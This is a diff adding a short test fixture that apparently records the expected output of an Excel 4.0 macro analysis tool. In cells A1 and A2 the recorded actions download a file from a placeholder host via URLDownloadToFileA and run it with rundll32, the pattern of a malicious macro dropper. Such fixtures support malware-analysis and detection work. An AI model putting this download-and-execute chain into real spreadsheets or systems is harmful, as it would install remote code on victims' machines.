@@ -1,0 +1,10 @@
+name: nested-call-exec-side-effects
+format: xls
+status: ok
+line_count: 5
+output:
+CELL:A1        , HostAction          , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://example.test/count.php","..\fikftkm.thj",0,0)
+CELL:A2        , HostAction          , EXEC("rundll32 ..\fikftkm.thj,StartW")
+CELL:A2        , FullEvaluation      , false
+CELL:A3        , FullEvaluation      , SET.NAME(__xlmacro_pass,true)
+CELL:A4        , End                 , HALT()
